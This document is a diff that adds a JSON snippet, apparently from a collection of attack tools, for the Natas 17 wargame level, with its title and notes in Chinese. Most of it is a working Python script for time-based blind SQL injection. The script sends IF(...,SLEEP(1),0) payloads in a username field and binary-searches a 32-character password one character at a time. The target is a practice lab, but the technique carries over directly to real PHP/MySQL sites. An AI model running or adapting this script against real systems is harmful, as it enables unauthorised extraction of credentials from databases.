@@ -1,0 +1,7 @@
+{
+  "id": "natas-time-blind-exec",
+  "title": "Natas 时间盲注：无回显时用 IF(...,SLEEP(1),0) 二分提取",
+  "purpose": "natas17 把 exists 回显注释掉，只有时间差可用；用 SLEEP 布尔 oracle 逐位提取下一关口令。",
+  "code": "# NATAS_TIME_BLIND_EXEC: 页面无回显，用 IF(...,SLEEP(1),0) 时间盲注提取 32 位口令\nimport base64\nimport time\nimport requests\n\nBASE = \"__BASE__\"\nUSER = \"__USER__\"\nPASSWORD = \"__PASSWORD__\"\nTARGET = \"__TARGET__\"\n\nsession = requests.Session()\nsession.headers.update({\n    \"Authorization\": \"Basic \" + base64.b64encode(f\"{USER}:{PASSWORD}\".encode()).decode()\n})\n\n\ndef blind(cond):\n    payload = TARGET + '\" AND IF(' + cond + ',SLEEP(1),0)#'\n    started = time.monotonic()\n    session.post(BASE + \"index.php?debug=1\",\n                 data={\"username\": payload}, timeout=20)\n    return time.monotonic() - started > 0.7\n\n\npassword = \"\"\nfor pos in range(1, 33):\n    lo, hi = 32, 126\n    while lo < hi:\n        mid = (lo + hi) // 2\n        if blind(\"ASCII(substr(password,%d,1))>%d\" % (pos, mid)):\n            lo = mid + 1\n        else:\n            hi = mid\n    password += chr(lo)\n    print(\"POS\", pos, password, flush=True)\n\nprint(\"RESULT:\", password, flush=True)\n",
+  "note": "只对 natas17 模式、源码 echo 被注释、只有 username 表单时执行一次；目标用户名由当前关卡+1 推出。"
+}
